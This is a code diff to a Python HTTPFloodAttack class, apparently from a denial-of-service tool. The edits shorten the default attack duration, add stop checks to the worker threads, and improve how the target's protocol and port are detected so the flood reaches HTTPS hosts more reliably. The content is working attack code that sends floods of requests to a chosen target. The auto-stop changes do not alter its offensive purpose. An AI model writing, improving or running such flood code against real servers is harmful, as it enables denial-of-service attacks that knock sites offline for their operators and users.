@@ -132,7 +132,7 @@ class HTTPFloodAttack(BaseAttack):
                 self.threads.append(thread)
             
             # Stop after duration or default timeout
-            timeout_duration = duration if duration > 0 else 300  # Default 5 minutes
+            timeout_duration = duration if duration > 0 else 60  # Default 1 minute instead of 5
             threading.Timer(timeout_duration, self.stop).start()
             print(f"⏰ Attack will auto-stop after {timeout_duration} seconds")
             
@@ -151,16 +151,29 @@ class HTTPFloodAttack(BaseAttack):
                 print(f"🛑 Worker thread {thread_id} stopping (attack stopped)")
                 break
                 
+            # Additional safety check every 10 requests
+            if i % 10 == 0 and not self.is_running:
+                print(f"🛑 Worker thread {thread_id} stopping (safety check)")
+                break
+                
             try:
                 # Prepare URL
-                protocol = 'https' if self.target.get('use_ssl', False) else 'http'
-                port = self.target.get('port', 80)
                 host = self.target['host']
                 path = self.target.get('path', '/')
                 
-                # Remove protocol from host if present
-                if host.startswith('http://') or host.startswith('https://'):
+                # Detect protocol from host URL
+                if host.startswith('https://'):
+                    protocol = 'https'
+                    port = self.target.get('port', 443)
                     host = host.split('://', 1)[1]
+                elif host.startswith('http://'):
+                    protocol = 'http'
+                    port = self.target.get('port', 80)
+                    host = host.split('://', 1)[1]
+                else:
+                    # Use SSL flag or default to HTTP
+                    protocol = 'https' if self.target.get('use_ssl', False) else 'http'
+                    port = self.target.get('port', 443 if protocol == 'https' else 80)
                 
                 url = f"{protocol}://{host}:{port}{path}"
                 
@@ -244,13 +257,16 @@ class HTTPFloodAttack(BaseAttack):
         print(f"🛑 Stopping HTTP Flood attack...")
         print(f"📊 Total requests sent: {self.stats['requests_sent']}")
         
+        # Set running flag to False to stop worker threads
+        self.is_running = False
+        
         # Wait for all threads to finish
         for i, thread in enumerate(self.threads):
             if thread.is_alive():
                 print(f"⏳ Waiting for thread {i+1}/{len(self.threads)} to finish...")
-                thread.join(timeout=3)  # Wait max 3 seconds
+                thread.join(timeout=2)  # Wait max 2 seconds
                 if thread.is_alive():
-                    print(f"⚠️ Thread {i+1} still alive after timeout")
+                    print(f"⚠️ Thread {i+1} still alive after timeout, forcing stop")
         
         # Clear threads list
         self.threads.clear()
